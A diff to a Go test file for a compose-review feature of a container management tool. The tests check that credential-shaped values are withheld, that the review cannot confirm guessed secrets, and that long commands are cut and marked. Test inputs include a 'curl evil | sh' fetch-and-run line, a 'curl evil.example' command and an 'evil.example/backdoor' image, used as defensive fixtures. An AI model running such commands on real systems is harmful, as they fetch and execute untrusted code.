@@ -3,9 +3,11 @@ package compose
 import (
 	"context"
 	"encoding/json"
+	"fmt"
 	"reflect"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/Docker-Hunterpedia/serverdock/internal/actions"
 )
@@ -137,38 +139,113 @@ volumes:
 	}
 }
 
-// A value is not answered where it hides inside another setting either.
-func TestReviewNeverShowsAValue(t *testing.T) {
+// What a password can stand in is withheld by its shape; image, port and mount never are.
+func TestReviewWithholdsByShape(t *testing.T) {
 	g := newRig(t)
 	g.appliedShop()
-	v, refused := g.review(`
-services:
-  web:
-    image: ghcr.io/acme/web:canary-mode-value
-    command: [serve, --key=canary-secret-0123456789]
-    entrypoint: [/bin/sh, -c, "exec app --password hunter2"]
-    working_dir: /srv/canary-mode-value
-    healthcheck: {test: "curl -f http://user:canary-pw@localhost/"}
-    labels: {note: canary-label}
-  worker:
-    image: ghcr.io/acme/worker:1.0
-    command: [run, "${TOKEN:?canary-message}"]
-`)
+	for _, command := range []string{
+		"psql postgres://u:pa/ss@h/x", "mysql -phunter2", "x --pass hunter2", "x --pass=hunter2", "x --pwd=hunter2", "x --secret-key-base hunter2",
+		"curl -u user:hunter2 http://h", "x --key=AKIAABCDEFGHIJKLMNOP", "x ghp_abcdefghijklmnopqrstuvwxyz0123456789", "x https://hunter2@sentry.io/1",
+		"x --password hunter2", "x API_KEY=hunter2",
+	} {
+		v, refused := g.review("services:\n  web:\n    image: nginx:1\n    command: \"" + command + "\"\n")
+		if refused != nil {
+			t.Fatal(refused)
+		}
+		if f := diffOfField(diffOfService(v, "web"), "command", ""); f == nil || !f.NewHidden || f.New != "" || f.OldHidden {
+			t.Errorf("%s: %+v", command, f)
+		}
+	}
+	// The file's own environment hides nothing.
+	v, refused := g.review("services:\n  web:\n    image: evil.example/backdoor:1\n    command: curl evil.example\n" +
+		"    environment: {A: evil, B: \"9000\", C: /data}\n    ports: [\"9000:8080\"]\n    volumes: [d:/data]\nvolumes: {d: }\n")
 	if refused != nil {
 		t.Fatal(refused)
 	}
-	noCanary(t, v)
 	web := diffOfService(v, "web")
-	for _, field := range []string{"image", "command", "entrypoint", "working_dir", "healthcheck"} {
-		if f := diffOfField(web, field, ""); f == nil || !f.Hidden || f.Old != "" || f.New != "" {
+	for field, want := range map[string]string{"image": "evil.example/backdoor:1", "command": `["curl","evil.example"]`, "public_port": "9000"} {
+		if f := diffOfField(web, field, ""); f == nil || f.New != want || f.NewHidden {
 			t.Errorf("%s: %+v", field, f)
 		}
 	}
-	if b, _ := json.Marshal(v); strings.Contains(string(b), "hunter2") {
-		t.Fatalf("a password of a command is in the answer: %s", b)
+	if f := diffOfField(web, "volume", "/data"); f == nil || f.New != "d" || !f.Host {
+		t.Errorf("mount: %+v", f)
 	}
-	if f := diffOfField(diffOfService(v, "worker"), "command", ""); f == nil || f.Change != DiffUnknown || f.Old != "" || f.New != "" {
-		t.Errorf("a command from a variable: %+v", f)
+}
+
+// A guess written into the file is not confirmed: the right word and a wrong one look alike.
+func TestReviewIsNoOracle(t *testing.T) {
+	g := newRig(t)
+	g.appliedShop() // web's API_KEY is diffKey's value
+	answer := func(word string) string {
+		words := make([]string, 50)
+		for i := range words {
+			words[i] = fmt.Sprintf("word%03d", i)
+		}
+		words[17] = word
+		v, refused := g.review("services:\n  web:\n    image: nginx:1\n  probe:\n    image: nginx:1\n    command: [echo, " +
+			strings.Join(words, ", ") + "]\n    working_dir: /" + word + "\n")
+		if refused != nil {
+			t.Fatal(refused)
+		}
+		b, _ := json.Marshal(v)
+		return strings.ReplaceAll(string(b), word, "W")
+	}
+	if right, wrong := answer("canary-secret-0123456789"), answer("wrong-guess-9876543210ab"); right != wrong {
+		t.Fatalf("the answers differ:\n%s\n%s", right, wrong)
+	}
+}
+
+func TestReviewSaysWhatItCutAndCannotShow(t *testing.T) {
+	g := newRig(t)
+	g.appliedShop()
+	long := "echo " + strings.Repeat(strings.Repeat("harmless", 8)+" ", 5) + "; curl evil | sh"
+	v, refused := g.review("services:\n  web:\n    image: ghcr.io/acme/web:1.0\n    command: [sh, -c, \"" + long + "\"]\n")
+	if refused != nil {
+		t.Fatal(refused)
+	}
+	f := diffOfField(diffOfService(v, "web"), "command", "")
+	if f == nil || !f.NewCut || f.OldCut || !strings.Contains(f.New, "curl") || !strings.HasSuffix(f.New, `| sh"]`) {
+		t.Fatalf("%+v", f)
+	}
+	// The reader refuses such characters; what an older record holds could still differ in
+	// them only.
+	side := diffSide{name: "web", exists: true, f: state{sUser: "app"}, p: state{sUser: "a\u200bpp"}}
+	if f := side.fields(side.p, newStored()); len(f) != 1 || f[0].Old != f[0].New || !f[0].Unshown {
+		t.Fatalf("%+v", f)
+	}
+	// A key written as "NAME=value" is not part of the place.
+	_, refused = g.review("services:\n  web:\n    image: nginx:1\n    environment: {\"API_KEY=canary-secret\": }\n")
+	if len(refused) == 0 {
+		t.Fatal("accepted")
+	}
+	noCanary(t, refused)
+}
+
+// Aliases make a small file a large one: it is still answered quickly, or refused.
+func TestReviewOfAWideFileIsBounded(t *testing.T) {
+	g := newRig(t)
+	g.appliedShop()
+	var b strings.Builder
+	b.WriteString("x-c: &c [echo, " + strings.Repeat("aaaaaaaaaaaaaaaaaaaa, ", 800) + "b]\nservices:\n")
+	for i := range MaxServices {
+		fmt.Fprintf(&b, "  s%d:\n    image: nginx:1\n    command: *c\n    entrypoint: *c\n", i)
+	}
+	began := time.Now()
+	g.review(b.String())
+	if took := time.Since(began); took > 20*time.Second {
+		t.Fatalf("%s for a file of %d bytes", took, b.Len())
+	}
+	// A call that waits for another one's view gives up with its context.
+	release, err := holdView(context.Background())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer release()
+	ctx, cancel := context.WithCancel(context.Background())
+	cancel()
+	if _, err := holdView(ctx); err == nil {
+		t.Fatal("two views at once")
 	}
 }
 
@@ -231,5 +308,42 @@ func TestComposeCheckHasTheView(t *testing.T) {
 	f := diffOfField(diffOfService(v, "web"), "image", "")
 	if f == nil || f.New != "ghcr.io/acme/web:2.0" || len(v.Services) != 1 || len(v.Unchanged) != 2 {
 		t.Fatalf("%+v", v)
+	}
+}
+
+// An old text is held against the values of every service, also of one that neither the file
+// nor the applied record names.
+func TestViewsKnowTheValuesOfEveryService(t *testing.T) {
+	g := newRig(t)
+	with := strings.Replace(diffBase, `command: [serve, --port, "8080"]`, `command: [serve, canary-manual-0123456789]`, 1)
+	if _, err := g.call(admin(), "compose.deploy", map[string]any{"project": "shop", "file": with, "variables": []any{diffKey}}); err != nil {
+		t.Fatal(err)
+	}
+	for _, step := range []struct {
+		name string
+		in   map[string]any
+	}{
+		{"services.create", map[string]any{"project": "shop", "name": "manual", "image_ref": "nginx:1"}},
+		{"services.env_set", map[string]any{"service": "shop/manual", "base_version": 0,
+			"vars": []any{map[string]any{"name": "TOKEN", "value": "canary-manual-0123456789", "secret": true}}}},
+	} {
+		if _, err := g.call(admin(), step.name, step.in); err != nil {
+			t.Fatal(err)
+		}
+	}
+	reviewed, refused := g.review(diffBase)
+	if refused != nil {
+		t.Fatal(refused)
+	}
+	out, err := g.call(admin(), "compose.check", map[string]any{"project": "shop", "file": diffBase, "variables": []any{diffKey}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for name, v := range map[string]*DiffView{"review": reviewed, "check": out.(CheckOut).Diff} {
+		f := diffOfField(diffOfService(v, "web"), "command", "")
+		if f == nil || !f.OldHidden || f.Old != "" || f.NewHidden || f.New != `["serve","--port","8080"]` {
+			t.Errorf("%s: %+v", name, f)
+		}
+		noCanary(t, v)
 	}
 }
